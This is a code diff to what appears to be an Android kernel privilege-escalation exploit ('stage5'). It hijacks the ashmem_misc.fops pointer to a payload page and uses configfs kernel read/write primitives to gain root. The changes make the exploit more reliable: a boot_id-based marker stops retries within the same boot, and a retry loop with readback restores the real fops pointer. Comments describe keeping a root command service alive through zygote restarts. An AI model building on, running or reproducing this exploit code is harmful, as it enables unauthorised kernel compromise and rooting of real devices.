@@ -1556,6 +1556,58 @@ static int wait_for_good_phase(uint32_t *last_seq, uint64_t min_us,
   }
 }
 
+/* ===================== 同 boot 中毒守卫（基于 boot_id 的持久状态标记） =====================
+ * 若某次尝试把 ashmem_misc.fops 写成 payload 页地址、但未能确认还原（或退出前状态不明），
+ * 本 boot 后续再打开 /dev/ashmem 会拿到悬空/错误 f_op，同 boot 重试极易崩溃。
+ * 记录当前 boot_id 到日志同目录的标记文件；同一 boot 内再次运行直接拒绝，重启后标记自然失效。 */
+static void noh_poison_path(char *out, size_t cap, const char *logpath) {
+  const char *slash = logpath ? strrchr(logpath, '/') : NULL;
+  if (slash) {
+    size_t dlen = (size_t)(slash - logpath);
+    if (dlen > cap - 48) dlen = cap - 48;
+    memcpy(out, logpath, dlen);
+    out[dlen] = 0;
+    snprintf(out + dlen, cap - dlen, "/.noh_ashmem_fops_poison");
+  } else {
+    snprintf(out, cap, "/data/local/tmp/.noh_ashmem_fops_poison");
+  }
+}
+
+static int noh_read_boot_id(char *out, size_t cap) {
+  int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return 0;
+  ssize_t n = read(fd, out, cap - 1);
+  close(fd);
+  if (n <= 0) return 0;
+  out[n] = 0;
+  while (n > 0 && (out[n - 1] == '\n' || out[n - 1] == '\r' || out[n - 1] == ' ')) out[--n] = 0;
+  return n > 0;
+}
+
+static int noh_poison_same_boot(const char *ppath) {
+  char cur[64] = {0}, saved[64] = {0};
+  if (!noh_read_boot_id(cur, sizeof(cur))) return 0;
+  int fd = open(ppath, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return 0;
+  ssize_t n = read(fd, saved, sizeof(saved) - 1);
+  close(fd);
+  if (n <= 0) return 0;
+  saved[n] = 0;
+  size_t l = strlen(saved);
+  while (l > 0 && (saved[l - 1] == '\n' || saved[l - 1] == '\r' || saved[l - 1] == ' ')) saved[--l] = 0;
+  return strcmp(cur, saved) == 0;
+}
+
+static void noh_poison_mark(const char *ppath) {
+  char cur[64] = {0};
+  if (!noh_read_boot_id(cur, sizeof(cur))) return;
+  int fd = open(ppath, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+  if (fd < 0) return;
+  ssize_t w = write(fd, cur, strlen(cur));
+  (void)w;
+  close(fd);
+}
+
 /* ===================== main ===================== */
 int main(int argc, char **argv) {
   setvbuf(stdout, NULL, _IONBF, 0);
@@ -1568,6 +1620,16 @@ int main(int argc, char **argv) {
   g_t0_ms = now_ms();
   g_logfd = open(logpath, O_WRONLY | O_CREAT | O_TRUNC | O_APPEND | O_CLOEXEC, 0644);
   LOG("==== stage5 start ==== uid=%d pid=%d log=%s", getuid(), getpid(), logpath);
+  char g_poison_path[256];
+  noh_poison_path(g_poison_path, sizeof(g_poison_path), logpath);
+  if (noh_poison_same_boot(g_poison_path)) {
+    LOG("[!] POISON_SAME_BOOT: 本次开机上一次尝试遗留了不确定的 ashmem_misc.fops 状态；同一 boot 内不再重试，请重启手机后再试");
+    LOG("[!] POISON_SAME_BOOT: previous attempt left ashmem_misc.fops uncertain in THIS boot; reboot before retrying (marker=%s)", g_poison_path);
+    LOG("[-] stage5 FAIL");
+    LOG("==== stage5 end ====");
+    if (g_logfd >= 0) close(g_logfd);
+    return 12;
+  }
   /* App 模式：从 zygote/App 进程组脱离（setsid）。这样即使之后为激活 Zygisk Next/
    * LSPosed 重启 zygote、或 App 被系统回收，本进程与 root 命令服务（子进程）也不会
    * 被 zygote 进程组连带杀死（进程组被杀会释放 payload 页 → panic/重启）。
@@ -1729,7 +1791,7 @@ int main(int argc, char **argv) {
   /* ---------- 阶段 5 判定：ashmem_misc.fops 劫持 + configfs kRead/kWrite ---------- */
   int pass = 0;
   int hfd = -1;
-  int hijacked = 0, safe_exit = 0;
+  int hijacked = 0, restored = 0, safe_exit = 0;
   {
     hfd = open("/dev/ashmem", O_RDWR | O_CLOEXEC);
     LOG("[*] hijack: open(/dev/ashmem) fd=%d errno=%d", hfd, errno);
@@ -1746,15 +1808,24 @@ int main(int argc, char **argv) {
       hijacked = (r1 == 8 && cur == (uint64_t)fake_fops);
       LOG("[*] kread(ashmem_misc.fops slot) ret=%zd errno=%d value=%016llx expect=%016zx -> %s",
           r1, errno, (unsigned long long)cur, (size_t)fake_fops, hijacked ? "HIJACKED" : "MISMATCH");
-      /* 尝试用 kwrite 还原全局 fops（未劫持时 pwrite 走真 ashmem fops → EINVAL，无害） */
+      /* 尝试用 kwrite 还原全局 fops（未劫持时 pwrite 走真 ashmem fops → EINVAL，无害）。
+       * 带少量重试与读回确认（restore + readback 双重确认）。 */
       uint64_t real_fops = g_text + OFF_ASHMEM_FOPS;
-      errno = 0;
-      ssize_t w1 = noh_kwrite(hfd, binwrite_target, &real_fops, 8);
-      int werr = errno;
+      ssize_t w1 = -1, r2 = -1;
+      int werr = 0;
       uint64_t back = 0;
-      errno = 0;
-      ssize_t r2 = noh_kread(hfd, binwrite_target, &back, 8);
-      int restored = (r2 == 8 && back == real_fops);
+      restored = 0;
+      for (int rt = 0; rt < 4 && !restored; rt++) {
+        errno = 0;
+        w1 = noh_kwrite(hfd, binwrite_target, &real_fops, 8);
+        werr = errno;
+        back = 0;
+        errno = 0;
+        r2 = noh_kread(hfd, binwrite_target, &back, 8);
+        restored = (r2 == 8 && back == real_fops);
+        if (restored) break;
+        usleep(1000);
+      }
       LOG("[*] restore ashmem_misc.fops: kwrite=%zd errno=%d kread=%zd value=%016llx %s",
           w1, werr, r2, (unsigned long long)back, restored ? "RESTORED" : "NOT_CONFIRMED");
       if (hijacked) {
@@ -2139,6 +2210,13 @@ int main(int argc, char **argv) {
       /* 打不开 /dev/ashmem：无法确认是否劫持成功；若之前刚写了 fops 则不能退出 */
       safe_exit = 1;
     }
+  }
+  /* 危险状态落盘标记（同 boot 不再重试）：劫持已生效但全局 fops 未确认还原，
+   * 或无法确认是否劫持（!safe_exit，将保活挂起）。重启后 boot_id 变化自动失效。 */
+  if ((hijacked && !restored) || !safe_exit) {
+    noh_poison_mark(g_poison_path);
+    LOG("[!] poison marked: %s (hijacked=%d restored=%d safe_exit=%d)",
+        g_poison_path, hijacked, restored, safe_exit);
   }
   LOG("[%s] stage5 %s", pass ? "+" : "-",
       pass ? "HIT: fops hijack + configfs kRead/kWrite OK" : "FAIL");
